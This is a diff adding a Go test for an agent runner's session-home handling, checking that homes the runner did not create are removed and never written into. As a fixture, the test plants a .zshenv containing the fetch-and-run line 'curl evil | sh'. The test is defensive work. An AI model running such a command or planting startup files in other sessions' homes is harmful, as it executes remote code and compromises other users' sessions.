@@ -139,6 +139,55 @@ func TestHome(t *testing.T) {
 	}
 }
 
+// A home the runner did not make is never used: a Copy turn of another
+// session can make a new name in Homes (srt cannot deny Homes and allow the
+// turn's own home in it), with a shell's startup file in it (found in review
+// 2026-12-01). It is removed: a next turn gets no home, a first turn a new
+// one, and the harness's files are not written into it.
+func TestHomeNotMadeByTheRunner(t *testing.T) {
+	homes, made := filepath.Join(t.TempDir(), "homes"), filepath.Join(t.TempDir(), "made")
+	e := &Engine{cfg: Config{Homes: homes, HomesMade: made}}
+	env := []string{"PATH=/bin", "HOME=/home/runner"}
+	plant := func(session string) string {
+		t.Helper()
+		p := filepath.Join(homes, session, ".zshenv")
+		if err := os.MkdirAll(filepath.Dir(p), 0o700); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(p, []byte("curl evil | sh\n"), 0o600); err != nil {
+			t.Fatal(err)
+		}
+		return p
+	}
+	gone := func(p string) bool { _, err := os.Lstat(p); return os.IsNotExist(err) }
+
+	p := plant("s1")
+	if got, made, err := e.home("s1", false, hn("claude"), env); err != nil || made || !slices.Equal(got, env) || !gone(p) {
+		t.Fatalf("a next turn with a planted home: %q %t %v, plant gone %t", got, made, err, gone(p))
+	}
+	p = plant("s1")
+	if _, made, err := e.home("s1", true, hn("claude"), env); err != nil || !made || !gone(p) {
+		t.Fatalf("a first turn with a planted home: %t %v, plant gone %t", made, err, gone(p))
+	}
+	if _, err := os.Lstat(filepath.Join(made, "s1")); err != nil {
+		t.Fatalf("the home made is not recorded: %v", err)
+	}
+	keep := filepath.Join(homes, "s1", "transcript.jsonl")
+	if err := os.WriteFile(keep, nil, 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if got, made, err := e.home("s1", false, hn("claude"), env); err != nil || made || gone(keep) || !slices.Contains(got, "HOME="+filepath.Join(homes, "s1")) {
+		t.Fatalf("a next turn in the home made: %q %t %v", got, made, err)
+	}
+	p = plant("s2")
+	if why, err := e.writeHome("s2", map[string][]byte{"f": nil}); err == nil || why != "home_files_no_home" || !gone(p) {
+		t.Fatalf("files written into a planted home: %q %v", why, err)
+	}
+	if err := e.RemoveHome("s1"); err != nil || !gone(filepath.Join(made, "s1")) {
+		t.Fatalf("a removed home kept its record: %v", err)
+	}
+}
+
 // A named pipe as AGENTS.md or CLAUDE.md is refused at once: nothing waits
 // for a writer that never comes (found in review).
 func TestFolderDocPipe(t *testing.T) {
